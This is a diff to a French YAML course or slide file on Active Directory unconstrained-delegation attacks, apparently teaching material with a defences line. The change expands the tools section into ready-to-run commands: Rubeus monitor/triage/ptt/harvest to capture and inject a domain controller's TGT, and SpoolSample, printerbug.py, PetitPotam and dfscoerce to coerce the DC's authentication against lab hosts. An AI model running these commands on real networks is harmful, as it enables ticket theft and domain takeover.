@@ -37,5 +37,6 @@ sections:
       - "**Parade** : retirer la case, traiter ces serveurs comme Tier 0, comptes privilégiés « sensibles » / Protected Users, spooler coupé sur les DC."
   - titre: Outils
     points:
-      - "`Rubeus monitor /interval:5 /filteruser:DC$` — capture les TGT entrants"
-      - "`SpoolSample` / `printerbug.py` pour la coercition"
+
+      - "`Rubeus.exe monitor /targetuser:DC01$ /interval:5 /nowrap` sur le serveur en délégation non contrainte — capture le TGT du DC dès qu'il s'authentifie (`Rubeus.exe triage` pour lister, `Rubeus.exe ptt /ticket:<base64>` pour injecter) ; sans élévation : `Rubeus.exe harvest /interval:5`."
+      - "Forcer le DC à s'authentifier : `SpoolSample.exe dc01.domaine.lab srv01.domaine.lab` (Windows) ou `printerbug.py 'domaine.lab/utilisateur:motdepasse@dc01.domaine.lab' srv01.domaine.lab` ; `PetitPotam.py` et `dfscoerce.py` pour les autres canaux."
